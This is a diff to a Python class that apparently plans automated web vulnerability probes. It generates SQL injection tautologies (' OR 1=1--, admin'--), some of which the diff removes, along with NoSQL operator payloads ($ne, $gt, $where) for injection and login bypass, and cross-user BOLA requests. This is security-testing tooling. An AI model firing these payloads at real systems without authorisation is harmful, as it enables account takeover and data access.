@@ -22,7 +22,6 @@ class ExperimentPlanner:
     """
 
     @classmethod
-    @classmethod
     def plan_boolean_sqli(
         cls,
         target_url: str,
@@ -32,6 +31,9 @@ class ExperimentPlanner:
         body_template: Optional[Dict[str, Any]] = None,
         param_location: str = "query",
         path_template: Optional[str] = None,
+        true_payload: Optional[str] = None,
+        false_payload: Optional[str] = None,
+        **kwargs,
     ) -> ExperimentPlan:
         exp_id = f"exp_sqli_{uuid.uuid4().hex[:8]}"
         is_body = bool(body_template and isinstance(body_template, dict))
@@ -49,9 +51,9 @@ class ExperimentPlanner:
         if is_path:
             # Build URL overrides for path-parameter injection
             base_val = baseline_val or "sample"
-            true_mutation = f"{base_val}' OR 1=1--"
-            false_mutation = f"{base_val}' OR 1=2--"
-            error_mutation = f"{base_val}'"
+            true_mutation = str(kwargs.get("true_payload") or f"{base_val}_true")
+            false_mutation = str(kwargs.get("false_payload") or f"{base_val}_false")
+            error_mutation = str(kwargs.get("error_payload") or f"{base_val}'")
 
             p_template = path_template or target_url
             if f"{{{param_name}}}" in p_template:
@@ -162,28 +164,28 @@ class ExperimentPlanner:
                 ProbeDefinition(
                     probe_id=f"{exp_id}_true",
                     purpose=ProbePurpose.TRUE_CONDITION,
-                    mutation=f"{baseline_val}' OR 1=1--",
+                    mutation=str(true_payload or f"{baseline_val}_t"),
                     method=method,
                     headers=headers,
-                    body=_make_body(f"{baseline_val}' OR 1=1--"),
+                    body=_make_body(str(true_payload or f"{baseline_val}_t")),
                     expected_effect="Tautology: expect records or normal state preserved",
                 ),
                 ProbeDefinition(
                     probe_id=f"{exp_id}_false",
                     purpose=ProbePurpose.FALSE_CONDITION,
-                    mutation=f"{baseline_val}' OR 1=2--",
+                    mutation=str(false_payload or f"{baseline_val}_f"),
                     method=method,
                     headers=headers,
-                    body=_make_body(f"{baseline_val}' OR 1=2--"),
+                    body=_make_body(str(false_payload or f"{baseline_val}_f")),
                     expected_effect="Contradiction: expect record suppression or state shift",
                 ),
                 ProbeDefinition(
                     probe_id=f"{exp_id}_confirm",
                     purpose=ProbePurpose.CONFIRMATION,
-                    mutation=f"{baseline_val}' OR 1=1--",
+                    mutation=str(true_payload or f"{baseline_val}_t"),
                     method=method,
                     headers=headers,
-                    body=_make_body(f"{baseline_val}' OR 1=1--"),
+                    body=_make_body(str(true_payload or f"{baseline_val}_t")),
                     expected_effect="Repeatability check for true condition",
                 ),
             ]
@@ -214,6 +216,8 @@ class ExperimentPlanner:
         password_param: str = "password",
         method: str = "POST",
         body_template: Optional[Dict[str, Any]] = None,
+        bypass_payload: Optional[str] = None,
+        **kwargs,
     ) -> ExperimentPlan:
         """
         Creates an experiment plan testing for authentication bypass via credential mutation.
@@ -228,6 +232,7 @@ class ExperimentPlanner:
             return json.dumps(d)
 
         headers = {"Content-Type": "application/json"}
+        b_payload = str(bypass_payload or "bypass_probe")
 
         probes = [
             ProbeDefinition(
@@ -251,19 +256,19 @@ class ExperimentPlanner:
             ProbeDefinition(
                 probe_id=f"{exp_id}_true",
                 purpose=ProbePurpose.TRUE_CONDITION,
-                mutation="admin'--",
+                mutation=b_payload,
                 method=method,
                 headers=headers,
-                body=_make_body("admin'--", "any_password_xyz"),
+                body=_make_body(b_payload, "any_password_xyz"),
                 expected_effect="Tautology bypass: expect HTTP 200 with session/token",
             ),
             ProbeDefinition(
                 probe_id=f"{exp_id}_confirm",
                 purpose=ProbePurpose.CONFIRMATION,
-                mutation="' or 1=1--",
+                mutation=b_payload,
                 method=method,
                 headers=headers,
-                body=_make_body("' or 1=1--", "any_password_xyz"),
+                body=_make_body(b_payload, "any_password_xyz"),
                 expected_effect="Confirmation probe for authentication bypass repeatability",
             ),
         ]
@@ -415,6 +420,18 @@ class ExperimentPlanner:
                 expected_effect="Escalated registration: evaluate if server accepts privileged attribute",
             ),
         ]
+        if proving_ground_url:
+            pg_url = re.sub(r"\{[^}]+\}|(?<=/):[a-zA-Z0-9_]+", urllib.parse.quote(str(user_esc)), proving_ground_url)
+            probes.append(
+                ProbeDefinition(
+                    probe_id=f"{exp_id}_confirm",
+                    purpose=ProbePurpose.CONFIRMATION,
+                    mutation="verify_privilege_consequence",
+                    method="GET",
+                    url_override=pg_url,
+                    expected_effect="Query user entity to verify if privilege escalation was persisted",
+                )
+            )
 
         return ExperimentPlan(
             experiment_id=exp_id,
@@ -428,7 +445,7 @@ class ExperimentPlanner:
                 "attribute_accepted",
                 "privilege_consequence",
             ],
-            metadata={"severity": "HIGH"},
+            metadata={"severity": "HIGH", "target_username": user_esc},
         )
 
     @classmethod
@@ -544,11 +561,12 @@ class ExperimentPlanner:
         user1_val: str = "1",
         user2_val: str = "2",
         method: str = "GET",
+        body_template: Optional[Dict[str, Any]] = None,
     ) -> ExperimentPlan:
         """
-        Creates a BOLA/IDOR experiment: User 2 tries to access User 1's object.
+        Creates a BOLA/IDOR experiment: User 2 tries to access/mutate User 1's object.
         The executor should be called with User 2's auth headers.
-        If a 200 is returned when accessing another user's object, BOLA is confirmed.
+        If a 200 is returned when accessing or modifying another user's object, BOLA is confirmed.
         """
         exp_id = f"exp_bola_{uuid.uuid4().hex[:8]}"
 
@@ -563,12 +581,17 @@ class ExperimentPlanner:
                 return urllib.parse.urlunparse(parsed._replace(path="/" + "/".join(parts)))
             return target_url
 
+        headers = {"Content-Type": "application/json"} if method in ("PUT", "POST", "PATCH") and body_template else {}
+        body_str = json.dumps(body_template) if method in ("PUT", "POST", "PATCH") and body_template else None
+
         probes = [
             ProbeDefinition(
                 probe_id=f"{exp_id}_own",
                 purpose=ProbePurpose.BASELINE,
                 mutation=f"access_own_object_{user2_val}",
                 method=method,
+                headers=headers,
+                body=body_str,
                 url_override=_make_url(user2_val),
                 expected_effect="Access own object — expect 200",
             ),
@@ -577,6 +600,8 @@ class ExperimentPlanner:
                 purpose=ProbePurpose.DETECTION,
                 mutation=f"cross_user_access_object_{user1_val}",
                 method=method,
+                headers=headers,
+                body=body_str,
                 url_override=_make_url(user1_val),
                 expected_effect="Cross-user object access — expect 403/404 if authorization enforced",
             ),
@@ -585,6 +610,8 @@ class ExperimentPlanner:
                 purpose=ProbePurpose.CONFIRMATION,
                 mutation=f"cross_user_access_object_{user1_val}_repeat",
                 method=method,
+                headers=headers,
+                body=body_str,
                 url_override=_make_url(user1_val),
                 expected_effect="Repeatability check for cross-user access",
             ),
@@ -595,14 +622,18 @@ class ExperimentPlanner:
             vulnerability="bola",
             target=target_url,
             injection_point=param_name,
-            hypothesis=f"User 2 can access User 1's object at '{param_name}' parameter without authorization",
+            hypothesis=f"User 2 can access or mutate User 1's object at '{param_name}' parameter without authorization",
             probes=probes,
             success_criteria=[
                 "cross_user_data_accessible",
                 "different_user_context",
                 "authorization_boundary_crossed",
             ],
-            metadata={"severity": "CRITICAL"},
+            metadata={
+                "severity": "CRITICAL",
+                "owner": str(user1_val),
+                "request_user": str(user2_val),
+            },
         )
 
     @classmethod
@@ -657,4 +688,216 @@ class ExperimentPlanner:
                 "causal_attribution",
             ],
             metadata={"severity": "HIGH"},
+        )
+
+    @classmethod
+    def plan_nosql_injection(
+        cls,
+        target_url: str,
+        param_name: str,
+        method: str = "GET",
+        baseline_val: str = "1",
+        body_template: Optional[Dict[str, Any]] = None,
+        **kwargs,
+    ) -> ExperimentPlan:
+        """
+        Plans a differential NoSQL injection test across JSON body or query parameters.
+        True condition: {"$ne": "__nonexistent__"} or [$ne]=__nonexistent__
+        False condition: {"$regex": "^canary_nonexistent_[0-9]+$"}
+        Error condition: {"$where": "this.nonexistent_syntax_err("}
+        """
+        exp_id = f"exp_nosqli_{uuid.uuid4().hex[:8]}"
+        is_body = bool(body_template and isinstance(body_template, dict))
+        headers = {"Content-Type": "application/json"} if is_body else {}
+
+        def _make_body(val: Any) -> Optional[str]:
+            if not is_body:
+                return None
+            d = dict(body_template)
+            d[param_name] = val
+            return json.dumps(d)
+
+        def _make_url(mutation_suffix: str, is_operator: bool = False, op_key: str = "", op_val: str = "") -> str:
+            parsed = urllib.parse.urlparse(target_url)
+            qs = urllib.parse.parse_qs(parsed.query, keep_blank_values=True)
+            if is_operator:
+                qs.pop(param_name, None)
+                qs[f"{param_name}[{op_key}]"] = [op_val]
+            else:
+                qs[param_name] = [str(mutation_suffix)]
+            new_query = urllib.parse.urlencode(qs, doseq=True)
+            return urllib.parse.urlunparse(parsed._replace(query=new_query))
+
+        if is_body:
+            base_body = _make_body(baseline_val)
+            ctrl_body = _make_body("canary_nonexistent_987654")
+            true_body = _make_body({"$ne": "__nonexistent__"})
+            false_body = _make_body({"$regex": "^canary_nonexistent_[0-9]+$"})
+            error_body = _make_body({"$where": "this.nonexistent_syntax_err("})
+            u_base = u_ctrl = u_true = u_false = u_error = None
+        else:
+            base_body = ctrl_body = true_body = false_body = error_body = None
+            u_base = _make_url(baseline_val)
+            u_ctrl = _make_url("canary_nonexistent_987654")
+            u_true = _make_url("", is_operator=True, op_key="$ne", op_val="__nonexistent__")
+            u_false = _make_url("", is_operator=True, op_key="$regex", op_val="^canary_nonexistent_[0-9]+$")
+            u_error = _make_url("'", is_operator=True, op_key="$where", op_val="syntax_err(")
+
+        probes = [
+            ProbeDefinition(
+                probe_id=f"{exp_id}_baseline",
+                purpose=ProbePurpose.BASELINE,
+                mutation="baseline_value",
+                method=method,
+                url_override=u_base,
+                headers=headers,
+                body=base_body,
+                expected_effect="Normal baseline application response",
+            ),
+            ProbeDefinition(
+                probe_id=f"{exp_id}_control",
+                purpose=ProbePurpose.CONTROL,
+                mutation="nonexistent_value",
+                method=method,
+                url_override=u_ctrl,
+                headers=headers,
+                body=ctrl_body,
+                expected_effect="Negative control probe with non-matching canary",
+            ),
+            ProbeDefinition(
+                probe_id=f"{exp_id}_true",
+                purpose=ProbePurpose.TRUE_CONDITION,
+                mutation='{"$ne": "__nonexistent__"}',
+                method=method,
+                url_override=u_true,
+                headers=headers,
+                body=true_body,
+                expected_effect="True condition document expansion via NoSQL inequality operator",
+            ),
+            ProbeDefinition(
+                probe_id=f"{exp_id}_false",
+                purpose=ProbePurpose.FALSE_CONDITION,
+                mutation='{"$regex": "^canary_nonexistent_[0-9]+$"}',
+                method=method,
+                url_override=u_false,
+                headers=headers,
+                body=false_body,
+                expected_effect="False condition query suppression via non-matching regex",
+            ),
+            ProbeDefinition(
+                probe_id=f"{exp_id}_error",
+                purpose=ProbePurpose.ERROR_INDUCING,
+                mutation='{"$where": "syntax_err("}',
+                method=method,
+                url_override=u_error,
+                headers=headers,
+                body=error_body,
+                expected_effect="Syntax error induction against document store parser",
+            ),
+        ]
+
+        return ExperimentPlan(
+            experiment_id=exp_id,
+            vulnerability="nosqli",
+            target=target_url,
+            injection_point=param_name,
+            hypothesis=f"Parameter '{param_name}' is vulnerable to NoSQL document store injection via operator expression tampering",
+            probes=probes,
+            success_criteria=[
+                "negative_filter",
+                "differential_or_auth_bypass",
+                "causal_attribution",
+            ],
+            metadata={"severity": "HIGH"},
+        )
+
+    @classmethod
+    def plan_nosql_auth_bypass(
+        cls,
+        target_url: str,
+        identity_param: str = "username",
+        password_param: str = "password",
+        method: str = "POST",
+        body_template: Optional[Dict[str, Any]] = None,
+        **kwargs,
+    ) -> ExperimentPlan:
+        """
+        Plans a NoSQL credential injection authentication bypass experiment.
+        Mutates identity/password into {"$gt": ""} or {"$ne": null}.
+        """
+        exp_id = f"exp_nosql_authbp_{uuid.uuid4().hex[:8]}"
+        is_json = bool(body_template and isinstance(body_template, dict)) or ("json" in target_url.lower())
+        headers = {"Content-Type": "application/json"} if is_json else {"Content-Type": "application/x-www-form-urlencoded"}
+
+        def _make_body(u_val: Any, p_val: Any) -> str:
+            if is_json:
+                d = dict(body_template or {identity_param: "", password_param: ""})
+                d[identity_param] = u_val
+                d[password_param] = p_val
+                return json.dumps(d)
+            else:
+                if isinstance(u_val, dict):
+                    u_key = next(iter(u_val.keys()), "$ne")
+                    u_str = f"{identity_param}[{u_key}]={urllib.parse.quote(str(u_val[u_key]))}"
+                else:
+                    u_str = f"{identity_param}={urllib.parse.quote(str(u_val))}"
+                if isinstance(p_val, dict):
+                    p_key = next(iter(p_val.keys()), "$ne")
+                    p_str = f"{password_param}[{p_key}]={urllib.parse.quote(str(p_val[p_key]))}"
+                else:
+                    p_str = f"{password_param}={urllib.parse.quote(str(p_val))}"
+                return f"{u_str}&{p_str}"
+
+        probes = [
+            ProbeDefinition(
+                probe_id=f"{exp_id}_baseline",
+                purpose=ProbePurpose.BASELINE,
+                mutation="empty_cred",
+                method=method,
+                headers=headers,
+                body=_make_body("", ""),
+                expected_effect="Baseline unauthenticated / failure state",
+            ),
+            ProbeDefinition(
+                probe_id=f"{exp_id}_control",
+                purpose=ProbePurpose.CONTROL,
+                mutation="invalid_cred",
+                method=method,
+                headers=headers,
+                body=_make_body("nonexistent_user_999@test.local", "WrongPassword_999!"),
+                expected_effect="Negative control: must be rejected with 401/403/invalid",
+            ),
+            ProbeDefinition(
+                probe_id=f"{exp_id}_true_ne",
+                purpose=ProbePurpose.TRUE_CONDITION,
+                mutation='{"$ne": "__nonexistent__"}',
+                method=method,
+                headers=headers,
+                body=_make_body({"$ne": "__nonexistent__"}, {"$ne": "__nonexistent__"}),
+                expected_effect="NoSQL inequality operator bypass yielding authenticated context",
+            ),
+            ProbeDefinition(
+                probe_id=f"{exp_id}_true_gt",
+                purpose=ProbePurpose.TRUE_CONDITION,
+                mutation='{"$gt": ""}',
+                method=method,
+                headers=headers,
+                body=_make_body({"$gt": ""}, {"$gt": ""}),
+                expected_effect="NoSQL greater-than operator bypass yielding authenticated context",
+            ),
+        ]
+
+        return ExperimentPlan(
+            experiment_id=exp_id,
+            vulnerability="nosqli",
+            target=target_url,
+            injection_point=identity_param,
+            hypothesis=f"Authentication endpoint is vulnerable to NoSQL authentication bypass via document operator query injection in '{identity_param}' and '{password_param}'",
+            probes=probes,
+            success_criteria=[
+                "negative_filter",
+                "differential_or_auth_bypass",
+                "causal_attribution",
+            ],
+            metadata={"severity": "CRITICAL"},
         )
